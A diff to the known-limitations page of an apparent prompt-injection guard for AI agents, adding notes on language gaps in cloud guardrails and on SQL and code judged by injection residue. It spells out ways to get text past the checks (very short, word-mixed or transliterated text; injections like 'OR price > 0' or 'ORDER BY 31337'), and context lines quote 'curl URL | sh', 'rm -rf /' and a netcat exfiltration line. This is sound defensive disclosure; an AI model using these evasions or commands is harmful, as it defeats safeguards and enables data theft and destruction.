@@ -38,7 +38,9 @@ Tracking: [Bench](bench.md)
 
 The injection classifiers flag 36% of benign non-English prompts. The opt-in translation pass (`CIGUA_TRANSLATE=1`) cuts that to 4% at the same recall, at about 0.7 s more per flagged prompt on CPU (0.3 s with the CTranslate2 int8 model). A mistranslation can hide an attack.
 
-Tracking: [ADR-0032](adr/0032-translation-pass.md)
+**Cloud guardrails read fewer languages.** A Bedrock guardrail on the classic tier checks English, French and Spanish, and Azure's Prompt Shields English. The `cloud-guardrails` plugin (0.2.0) reports text in another language as not checked, so the route's failure mode decides: `closed` blocks your users who write in it, `open` lets it pass, flagged. It does not check that text, and it does not translate it. It tells the language from the words and letters, so an attacker who writes one to three words, mixes two languages word by word or writes Russian in Latin letters can still have a text counted as checked ([languages](https://github.com/Ayege/Cigua/blob/main/plugins/cloud-guardrails/README.md#languages)). The guard applies the failure mode even when another plugin, such as `ml-detectors`, did check the text.
+
+Tracking: [ADR-0032](adr/0032-translation-pass.md), [threat T319](threat-model.md)
 
 ## Windowed streaming is opt-in
 
@@ -206,6 +208,14 @@ Tracking: [agent security](agent-security.md)
 Since coraza-crs 0.8.0 a command on a line of its own gets the verdict it gets alone. `curl URL | sh`, `rm -rf /` and `; cat notes | nc HOST PORT` were caught in a prompt or a tool result only when another line stood before them; now they are not. A tool call is read as before.
 
 Tracking: [Bench](bench.md#pipe-to-shell-installers-b549)
+
+## SQL and code written whole are judged by what an injection leaves behind
+
+Since coraza-crs 0.9.0 a complete SQL statement, or a schema with the statements that use it, is reported below the default threshold unless it carries a sign of injection ([runtime guard](runtime-guard.md)). An injected value is caught as before while it is a value. Once an agent has put it into a finished statement, an injection that leaves none of the signs passes: `OR name IS NOT NULL`, `OR price > 0`, `ORDER BY 31337` to count columns, or a query of a created table added after a condition. So does a harmful statement nobody injected (`DELETE FROM users`), which no rule here ever judged: limit what a database tool may do with its own account and an [agent policy](agent-security.md).
+
+Ordinary SQL is still flagged when it uses `UNION`, a comment at the end of a line, a function an injection uses (`ASCII`, `HEX`, `MD5`), a table the script does not create after a first query, or a backslash in a string; so is SQL with sentences around it inside a tool call's argument, and a script cut by the 64 KiB window. Python that calls `eval` or `exec`, or defines a function with the name of a PHP one (`strlen`), is flagged. Whole program files mostly are too: 92 of 110 modules of Python's standard library, sent as a tool call's `code` argument, are flagged as CG-CODE-001 and 71 as CG-SQL-001, because CRS sees that code is there, not what it does. On a tool that takes programs, turn the two ids to `flag` in the route's profile and rely on flow control, approval and a sandbox.
+
+Tracking: [Bench](bench.md)
 
 ## Some attack commands in tool calls pass the default profile
 
